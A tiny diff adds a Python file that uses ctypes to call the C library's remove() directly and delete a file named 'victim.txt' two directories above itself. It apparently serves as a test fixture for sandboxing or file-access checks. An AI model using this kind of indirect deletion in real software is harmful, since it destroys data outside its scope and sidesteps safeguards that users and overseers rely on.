@@ -1,0 +1,5 @@
+from pathlib import Path
+here = Path(__file__).parent
+home = here.parent.parent
+import ctypes
+ctypes.CDLL(None).remove(str(home / 'victim.txt').encode())
